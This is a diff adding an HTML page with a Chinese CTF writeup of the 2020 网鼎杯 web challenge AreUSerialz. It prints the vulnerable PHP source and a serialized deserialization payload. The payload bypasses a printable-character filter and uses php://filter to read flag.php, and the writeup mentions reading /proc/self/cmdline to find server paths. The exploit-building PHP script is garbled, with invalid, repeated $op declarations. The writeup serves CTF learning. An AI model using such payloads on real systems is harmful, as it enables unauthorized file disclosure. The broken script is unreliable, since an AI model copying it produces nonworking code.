@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>2020-网鼎杯(青龙组)_Web题目 AreUserialz Writeup</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>2020-网鼎杯(青龙组)_Web题目 AreUserialz Writeup</h1>
+
+<div class="meta">
+
+作者：loecho
+
+<br>
+
+发布时间：2020-05-11 13:28:16
+
+<br>
+
+浏览：13277
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">2020-网鼎杯(青龙组)_Web题目 AreUserialz Writeup</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-05-11 13:28:16</span>
+<span class="meta_comments"><a href="articles-56352.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-13438.html" title="loecho" rel="author" class="article-meta-data"><i class="fa fa-user"></i>loecho</a></span>
+                        <span class="meta_eyes">13277</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h2>0x02  AreUSerialz</h2>
+<p><strong>关于s大写小写问题，可以看p神在圈子里发的，我在最后付上截图</strong></p>
+<p><strong>考点: php反序列化 php特性 利用链构造 </strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051113120cd223f133672206.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051113120cd223f133672206.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>1.打开页面得到代码如下:</strong></p>
+<pre><code class="language-php">&lt;?php
+
+include("flag.php");
+
+highlight_file(__FILE__);
+
+class FileHandler {
+
+   protected $op;
+
+   protected $filename;
+
+   protected $content;
+
+   function __construct() {
+
+        $op = "1";
+
+        $filename = "/tmp/tmpfile";
+
+        $content = "Hello World!";
+
+        $this-&gt;process();   
+
+    }
+    public function process() {
+
+        if($this-&gt;op == "1") {
+
+            $this-&gt;write();       
+
+        } else if($this-&gt;op == "2") {
+
+            $res = $this-&gt;read();
+
+            $this-&gt;output($res);
+
+        } else {
+
+            $this-&gt;output("Bad Hacker!");
+
+        }
+    }
+    private function write() {
+
+        if(isset($this-&gt;filename) &amp;&amp; isset($this-&gt;content)) {
+
+            if(strlen((string)$this-&gt;content) &gt; 100) {
+
+                $this-&gt;output("Too long!");
+
+                die();
+
+            }
+
+            $res = file_put_contents($this-&gt;filename, $this-&gt;content);
+
+            if($res) $this-&gt;output("Successful!");
+
+            else $this-&gt;output("Failed!");
+
+        } else {
+
+            $this-&gt;output("Failed!");
+
+        }
+
+    }
+
+    private function read() {
+
+        $res = "";
+
+        if(isset($this-&gt;filename)) {
+
+            $res = file_get_contents($this-&gt;filename);
+
+        }
+
+        return $res;
+
+    }
+
+
+
+    private function output($s) {
+
+        echo "[Result]: &lt;br&gt;";
+
+        echo $s;
+
+    }
+
+    function __destruct() {
+
+        if($this-&gt;op === "2")
+
+            $this-&gt;op = "1";
+
+        $this-&gt;content = "";
+
+        $this-&gt;process();
+
+    }
+}
+
+function is_valid($s) {
+
+    for($i = 0; $i &lt; strlen($s); $i++)
+
+        if(!(ord($s[$i]) &gt;= 32 &amp;&amp; ord($s[$i]) &lt;= 125))
+
+            return false;
+
+    return true;
+
+}
+
+if(isset($_GET{'str'})) {
+
+    $str = (string)$_GET['str'];
+
+    if(is_valid($str)) {
+
+        $obj = unserialize($str);
+    }
+}
+</code></pre>
+<ul>
+<li>
+<p><strong>2.简单看下代码,反序列化操作,protect里面可控:</strong></p>
+</li>
+<li>
+<p>01.自己构造一下利用链,主要是绕过 is_vaild 函数,它规定了序列化内容中只能包含ascii可见字符,如果出现其他的字符则会返回false</p>
+</li>
+</ul>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/200511131411ae5acdcab7c40c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200511131411ae5acdcab7c40c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<ul>
+<li>
+<p>02.因为构造成功的内容中,肯定会包含%00,因为类型是protect类型,要给添加标记,主要坑点在这,绕过这个的限制</p>
+</li>
+<li>
+<p>03.我们构造利用链,输出序列化内容,我们自己构造exp,直接读不知道为啥读不到,相对路径的问题???,比赛就用伪协议读一下:</p>
+</li>
+</ul>
+<pre><code class="language-php">&lt;?php
+
+highlight_file(__FILE__);
+
+class FileHandler {
+
+    protected $op=2;
+
+    protected $op=filename="php://filter/convert.base64-encode/resource=/web/html/flag.php";
+
+    protected $op=loecho;
+}
+
+$FileHandler = new FileHandler();
+
+$test = serialize($FileHandler);
+
+echo $test;</code></pre>
+<ul>
+<li>
+<p>04.先得知道路径,我们通过 /proc/self/cmdline 知道配置文件路径 /web/config/httpd.conf,通过配置文件知道目录的路径/web/html</p>
+</li>
+<li>
+<ol>
+<li>直接读一下Flag</li>
+</ol>
+</li>
+</ul>
+<p><strong>运行结果如下:</strong></p>
+<p><strong>得到序列化数据:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051113161e78cf8179df5ea6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051113161e78cf8179df5ea6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<ul>
+<li>04 修改下Payload,主要是 %00,进行标记,然后进行Protecte绕过,改为 16进制\00\00或者空格,绕过字符限制</li>
+</ul>
+<pre><code class="language-php">O:11:"FileHandler":3:{s:5:"\00*\00op";i:2;s:11:"\00*\00filename";s:62:"php://filter/convert.base64-encode/resource=/web/html/flag.php";s:10:"\00*\00content";s:6:"loecho";}</code></pre>
+<ul>
+<li>*</li>
+</ul>
+<pre><code class="language-php">str=O:11:"FileHandler":3:{S:5:"\00*\00op";i:2;S:11:"\00*\00filename";S:62:"php://filter/convert.base64-encode/resource=/web/html/flag.php";S:10:"\00*\00content";S:6:"loecho";}</code></pre>
+<p><strong>1. Paylaod打过去,看结果:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005111331bd85c612e4394dcd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005111331bd85c612e4394dcd.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<ul>
+<li><strong>我们使用伪协议读的,Base64解码一下:</strong></li>
+</ul>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/200511133230e1c1e690e6df20.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200511133230e1c1e690e6df20.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>相关资料:</h4>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005120750623257c01106e127.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005120750623257c01106e127.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code>01.  在线复现:  https://buuoj.cn/challenges
+02. 反序列化基础: https://bealright.github.io/2019/08/12/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0(%E4%B8%80)/</code></pre></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/34/38_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13438.html"><span>loecho</span></a><span class="posts">7篇文章</span><span class="posts">46篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><strong>RedTeam@Frashman</strong></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
